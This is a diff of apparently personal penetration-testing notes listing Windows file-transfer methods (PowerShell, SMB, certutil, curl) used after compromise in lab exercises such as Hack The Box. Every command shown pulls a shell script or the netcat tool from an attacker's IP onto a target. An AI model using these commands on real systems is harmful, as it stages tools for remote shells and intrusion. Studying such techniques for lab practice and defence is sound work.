@@ -23,18 +23,31 @@ __curl http://www.google.com/favicon.ico > mine.ico
 ```
 
 # Windows
-### Also Check the powershell tab
-```
+### Powershell
+Checking more from the "Hacker-tools" plugin
+```cmd
 powershell IWR http://10.10.16.9/shell.bat -OutFile shell.bat
+
+powershell -c wget http://10.10.16.12/nc.exe -outfile c:\\windows\\temp\\nc.exe
 ```
+
 ### SMB
 ```
 python3 /usr/share/doc/python3-impacket/examples/smbserver.py kali .
 copy \\10.10.16.9\kali\nc.exe nc.exe
 ```
+
 ### certutil 
-```
+```cmd
 certutil -urlcache -f http://10.10.16.9/nc.exe nc.exe
 ```
+
+### curl
+```cmd
+curl 10.10.16.12/nc64.exe -o c:\\windows\\temp\\nc64.exe
+```
+
 ### HTB Academy Module
-or this one https://isroot.nl/2018/07/09/post-exploitation-file-transfers-on-windows-the-manual-way/
+
+### Others
+* https://isroot.nl/2018/07/09/post-exploitation-file-transfers-on-windows-the-manual-way/
